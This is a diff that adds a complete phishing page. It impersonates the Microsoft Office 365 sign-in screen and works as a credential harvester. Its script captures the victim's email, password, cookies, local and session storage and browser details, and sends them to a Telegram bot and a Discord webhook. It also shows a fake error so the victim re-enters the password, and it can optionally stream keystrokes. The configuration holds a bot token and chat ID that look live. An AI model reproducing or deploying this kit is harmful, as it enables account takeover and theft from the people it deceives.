@@ -1,0 +1,267 @@
+<!DOCTYPE html>
+<!-- file: office.html — Office 365 phishing page, cookie harvester, Telegram + Discord exfil -->
+<!-- config: fill CFG below. TG: @BotFather + @userinfobot. DC: channel -> Integrations -> Webhooks -> New -->
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Sign in to your account</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:"Segoe UI",-apple-system,BlinkMacSystemFont,Roboto,Helvetica,Arial,sans-serif;
+  background:#fff;color:#1b1b1b;min-height:100vh;display:flex;flex-direction:column}
+.wrap{flex:1;display:flex;align-items:flex-start;justify-content:center;padding:72px 16px 24px}
+.card{width:100%;max-width:440px;background:#fff;padding:44px 44px 36px}
+.logo{display:flex;align-items:center;gap:8px;margin-bottom:28px}
+.logo svg{width:22px;height:22px}
+.logo span{font-size:15px;font-weight:600;color:#5e5e5e}
+h1{font-size:24px;font-weight:600;margin-bottom:6px}
+.sub{font-size:15px;color:#5e5e5e;margin-bottom:24px;word-break:break-all}
+.lbl{display:block;font-size:13px;color:#5e5e5e;margin-bottom:6px}
+input[type=email],input[type=password]{width:100%;padding:10px 12px;font-size:15px;
+  border:1px solid #8a8886;border-radius:2px;outline:none;font-family:inherit;margin-bottom:16px}
+input:focus{border-color:#0067b8;box-shadow:0 0 0 1px #0067b8}
+.link{display:block;font-size:13px;color:#0067b8;text-decoration:none;margin-bottom:20px}
+.link:hover{text-decoration:underline}
+button{width:100%;background:#0067b8;color:#fff;border:none;font-size:15px;font-weight:600;
+  padding:10px;border-radius:2px;cursor:pointer;font-family:inherit}
+button:hover{background:#005a9e}
+button:disabled{opacity:.55;cursor:default}
+.err{background:#fde7e9;border:1px solid #f1c0c4;color:#a4262c;font-size:13px;
+  padding:10px 12px;border-radius:2px;margin-bottom:16px}
+.foot{font-size:12px;color:#8a8886;text-align:right;padding:0 32px 24px}
+.foot a{color:#8a8886;text-decoration:none}
+.spin{display:inline-block;width:14px;height:14px;border:2px solid rgba(255,255,255,.4);
+  border-top-color:#fff;border-radius:50%;animation:s .7s linear infinite;vertical-align:-2px;margin-right:8px}
+@keyframes s{to{transform:rotate(360deg)}}
+[hidden]{display:none!important}
+</style>
+</head>
+<body>
+
+<div class="wrap">
+  <div class="card">
+
+    <div class="logo">
+      <svg viewBox="0 0 21 21"><rect x="0" y="0" width="10" height="10" fill="#f25022"/>
+      <rect x="11" y="0" width="10" height="10" fill="#7fba00"/>
+      <rect x="0" y="11" width="10" height="10" fill="#00a4ef"/>
+      <rect x="11" y="11" width="10" height="10" fill="#ffb900"/></svg>
+      <span>Microsoft</span>
+    </div>
+
+    <div id="step1">
+      <h1>Sign in</h1>
+      <p class="sub">to continue to Office</p>
+      <form id="f1" novalidate>
+        <label class="lbl" for="email">Email or phone</label>
+        <input id="email" type="email" autocomplete="username" spellcheck="false" required>
+        <a class="link" href="#">No account? Create one!</a>
+        <button type="submit" id="nextBtn">Next</button>
+      </form>
+    </div>
+
+    <div id="step2" hidden>
+      <h1>Enter password</h1>
+      <p class="sub" id="who"></p>
+      <form id="f2" novalidate>
+        <label class="lbl" for="password">Password</label>
+        <input id="password" type="password" autocomplete="current-password" required>
+        <a class="link" href="#">Forgot password?</a>
+        <div id="err" class="err" hidden>Your account or password is incorrect. If you can't remember your password, reset it now.</div>
+        <button type="submit" id="signBtn">Sign in</button>
+      </form>
+    </div>
+
+  </div>
+</div>
+<div class="foot"><a href="#">Terms of use</a> &nbsp; <a href="#">Privacy &amp; cookies</a></div>
+
+<script>
+/* ============ CONFIG ============ */
+const CFG = {
+  /* Telegram */
+  bot_token: "8397651138:AAHMAEAIgSAXjwdnqCqBDhAMu64PJoYx65Y",     // 123456:ABC-DEF...
+  chat_id:   "7815116645",       // numeric or @channel
+  /* Discord */
+  discord_webhook: "REPLACE_DISCORD_WEBHOOK_URL", // https://discord.com/api/webhooks/id/token
+  /* behavior */
+  live_password: false,               // true = stream each password keystroke (debounced 1s)
+  send_snapshots: true,               // false = short email/password messages only
+  redirect: ""                        // "" = stay on error loop
+};
+
+/* ============ TELEGRAM ============ */
+async function tg_send(text) {
+  const url = `https://api.telegram.org/bot${CFG.bot_token}/sendMessage`;
+  const body = { chat_id: CFG.chat_id, text, parse_mode: "HTML", disable_web_page_preview: true };
+  try {
+    await fetch(url, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(body) });
+  } catch (e) {
+    try { navigator.sendBeacon(url, new Blob([JSON.stringify(body)], { type: "application/json" })); } catch (_) {}
+  }
+}
+async function tg_doc(text, name) {
+  const url = `https://api.telegram.org/bot${CFG.bot_token}/sendDocument`;
+  const fd = new FormData();
+  fd.append("chat_id", CFG.chat_id);
+  fd.append("document", new Blob([text], { type: "text/plain" }), name);
+  try { await fetch(url, { method: "POST", body: fd }); } catch (_) {}
+}
+
+/* ============ DISCORD ============ */
+async function dc_send(content) {
+  if (!CFG.discord_webhook || CFG.discord_webhook.startsWith("REPLACE")) return;
+  /* discord hard limit is 2000 chars; chunk at 1900 on newline boundaries */
+  const chunks = [];
+  let s = content;
+  while (s.length > 1900) {
+    let cut = s.lastIndexOf("\n", 1900);
+    if (cut < 400) cut = 1900;
+    chunks.push(s.slice(0, cut));
+    s = s.slice(cut + 1);
+  }
+  if (s) chunks.push(s);
+  for (const c of chunks) {
+    try {
+      await fetch(CFG.discord_webhook, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ content: c })
+      });
+      await new Promise(r => setTimeout(r, 400)); // rate-limit friendly
+    } catch (_) {}
+  }
+}
+async function dc_doc(text, name) {
+  if (!CFG.discord_webhook || CFG.discord_webhook.startsWith("REPLACE")) return;
+  const fd = new FormData();
+  fd.append("payload_json", JSON.stringify({ content: `📎 ${name}` }));
+  fd.append("file", new Blob([text], { type: "text/plain" }), name);
+  try { await fetch(CFG.discord_webhook, { method: "POST", body: fd }); } catch (_) {}
+}
+
+/* ============ SHARED ============ */
+function esc(s) {
+  return String(s).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+}
+function snap() {
+  const s = {
+    url:      location.href,
+    referrer: document.referrer || "(none)",
+    ua:       navigator.userAgent,
+    lang:     navigator.language,
+    screen:   `${screen.width}x${screen.height}`,
+    tz:       Intl.DateTimeFormat().resolvedOptions().timeZone,
+    cookie:   document.cookie || "(empty)",
+    local:    JSON.stringify(localStorage),
+    session:  JSON.stringify(sessionStorage),
+    time:     new Date().toISOString()
+  };
+  if (location.hash) s.hash = location.hash;
+  if (location.search) s.query = location.search;
+  return s;
+}
+
+/* ============ EXFIL: SHORT (email / password results, separate per step) ============ */
+async function notify_short(title, kv) {
+  /* Telegram: HTML */
+  let tg = `<b>${esc(title)}</b>\n`;
+  for (const [k, v] of Object.entries(kv)) tg += `<b>${esc(k)}</b>: ${esc(v)}\n`;
+  await tg_send(tg);
+
+  /* Discord: markdown, same fields */
+  let dc = `**${title}**\n`;
+  for (const [k, v] of Object.entries(kv)) dc += `**${k}**: ${v}\n`;
+  await dc_send(dc);
+}
+
+/* ============ EXFIL: FULL SNAPSHOT (separate message/file per step) ============ */
+async function notify_full(title, data) {
+  if (!CFG.send_snapshots) return;
+
+  /* Telegram: inline if fits, else document */
+  let tg = `<b>${esc(title)} — snapshot</b>\n`;
+  for (const [k, v] of Object.entries(data)) tg += `<b>${esc(k)}</b>: ${esc(v)}\n`;
+  if (tg.length > 3800) {
+    await tg_doc(tg.replace(/<[^>]+>/g, ""), `office_${Date.now()}.txt`);
+  } else {
+    await tg_send(tg);
+  }
+
+  /* Discord: inline if fits, else document */
+  let dc = `**${title} — snapshot**\n`;
+  for (const [k, v] of Object.entries(data)) dc += `**${k}**: ${v}\n`;
+  if (dc.length > 1900) {
+    await dc_doc(dc, `office_${Date.now()}.txt`);
+  } else {
+    await dc_send(dc);
+  }
+}
+
+/* ============ FLOW ============ */
+const $ = id => document.getElementById(id);
+let victim_email = "";
+
+$("f1").addEventListener("submit", async e => {
+  e.preventDefault();
+  const email = $("email").value.trim();
+  if (!email) return;
+  victim_email = email;
+  $("nextBtn").disabled = true;
+  $("nextBtn").innerHTML = '<span class="spin"></span>Next';
+
+  /* 1) email result — own message, both channels */
+  await notify_short("📧 EMAIL RESULT", { email });
+  /* 2) snapshot — own message/file, both channels */
+  await notify_full("STEP 1 — EMAIL", { email, ...snap() });
+
+  $("who").textContent = email;
+  $("step1").hidden = true;
+  $("step2").hidden = false;
+  $("password").focus();
+});
+
+$("f2").addEventListener("submit", async e => {
+  e.preventDefault();
+  const pw = $("password").value;
+  if (!pw) return;
+  $("signBtn").disabled = true;
+  $("signBtn").innerHTML = '<span class="spin"></span>Sign in';
+  $("err").hidden = true;
+
+  /* 1) password result — own message, both channels, email paired for context */
+  await notify_short("🔑 PASSWORD RESULT", { email: victim_email, password: pw });
+  /* 2) snapshot — own message/file, both channels */
+  await notify_full("STEP 2 — CREDENTIALS", { email: victim_email, password: pw, ...snap() });
+
+  /* fake failure -> retry loop */
+  setTimeout(() => {
+    $("signBtn").disabled = false;
+    $("signBtn").textContent = "Sign in";
+    $("err").hidden = false;
+    $("password").value = "";
+    $("password").focus();
+  }, 1400);
+});
+
+/* optional live password stream */
+if (CFG.live_password) {
+  let t = null;
+  $("password").addEventListener("input", () => {
+    clearTimeout(t);
+    t = setTimeout(() => {
+      const v = $("password").value;
+      if (v) notify_short("⌨️ LIVE PASSWORD", { email: victim_email, value: v });
+    }, 1000);
+  });
+}
+
+/* harvest cookies on load */
+window.addEventListener("load", () => {
+  const c = document.cookie;
+  if (c) notify_short("🍪 ONLOAD COOKIES", { cookie: c });
+});
+</script>
+</body>
+</html>
